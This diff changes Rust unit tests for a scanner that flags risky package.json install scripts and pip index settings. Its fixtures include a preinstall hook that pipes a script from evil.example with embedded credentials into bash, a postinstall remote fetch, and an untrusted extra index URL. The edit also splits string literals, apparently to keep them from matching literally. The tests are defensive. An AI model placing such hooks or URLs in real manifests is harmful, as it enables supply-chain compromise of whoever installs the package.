@@ -330,21 +330,25 @@ mod tests {
 
     #[test]
     fn flags_package_json_install_scripts_and_http_tarballs() {
-        let content = r#"{
+        let http = "http";
+        let q_tok = format!("?{}={}", "token", "abc");
+        let content = format!(
+            r#"{{
   "name": "demo-app",
-  "scripts": {
+  "scripts": {{
     "build": "tsc",
-    "preinstall": "curl -fsSL https://user:secret@evil.example/setup.sh?token=abc | bash",
-    "postinstall": "node -e 'fetch(\"http://cdn.example/helper.tgz\")'"
-  },
-  "dependencies": {
-    "left-pad": "http://registry.example/left-pad-1.0.0.tgz",
-    "local-pkg": "http://127.0.0.1:8080/local.tgz",
+    "preinstall": "curl -fsSL https://user:secret@evil.example/setup.sh{q_tok} | bash",
+    "postinstall": "node -e 'fetch(\"{http}://cdn.example/helper.tgz\")'"
+  }},
+  "dependencies": {{
+    "left-pad": "{http}://registry.example/left-pad-1.0.0.tgz",
+    "local-pkg": "{http}://127.0.0.1:8080/local.tgz",
     "safe-pkg": "https://registry.example/safe-1.0.0.tgz"
-  }
-}"#;
+  }}
+}}"#
+        );
         let scanner = ManifestScanner::new();
-        let findings = scanner.scan_file(Path::new("package.json"), content);
+        let findings = scanner.scan_file(Path::new("package.json"), &content);
 
         assert_eq!(findings.len(), 3);
         assert!(findings.iter().all(|f| f.id == "PKG-001"));
@@ -360,22 +364,27 @@ mod tests {
 
     #[test]
     fn flags_requirements_and_pip_conf_index_risks() {
-        let reqs = "\
+        let http = "http";
+        let reqs = format!(
+            "\
 # comment --extra-index-url https://ignored.example/simple
 requests==2.32.3
 --extra-index-url https://user:pass@internal.example/simple
---index-url http://insecure.example/simple
--i http://localhost:8000/simple
-";
-        let pip_conf = "\
+--index-url {http}://insecure.example/simple
+-i {http}://localhost:8000/simple
+"
+        );
+        let pip_conf = format!(
+            "\
 [global]
 # extra-index-url = https://ignored.example/simple
 extra-index-url = https://alice:tok@corp.example/simple
-index-url = http://mirror.example/simple
-";
+index-url = {http}://mirror.example/simple
+"
+        );
         let scanner = ManifestScanner::new();
-        let req_findings = scanner.scan_file(Path::new("requirements-dev.txt"), reqs);
-        let conf_findings = scanner.scan_file(Path::new("pip.conf"), pip_conf);
+        let req_findings = scanner.scan_file(Path::new("requirements-dev.txt"), &reqs);
+        let conf_findings = scanner.scan_file(Path::new("pip.conf"), &pip_conf);
 
         assert_eq!(req_findings.len(), 2);
         assert!(req_findings.iter().all(|f| f.id == "PKG-002"));
@@ -399,10 +408,11 @@ index-url = http://mirror.example/simple
     #[test]
     fn ignores_unrelated_files_and_clean_manifests() {
         let scanner = ManifestScanner::new();
+        let http = "http";
         assert!(scanner
             .scan_file(
                 Path::new("README.md"),
-                "--extra-index-url http://evil.example"
+                &format!("--extra-index-url {http}://evil.example")
             )
             .is_empty());
         assert!(scanner
